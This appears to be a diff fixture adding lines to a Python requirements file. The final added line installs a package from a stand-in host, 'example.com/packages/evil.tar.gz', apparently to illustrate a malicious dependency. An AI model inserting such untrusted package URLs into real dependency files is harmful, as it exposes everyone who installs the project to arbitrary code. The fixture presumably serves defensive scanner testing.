@@ -1,0 +1,4 @@
+django==3.2.0
+flask
+requests==2.31.0
+http://example.com/packages/evil.tar.gz
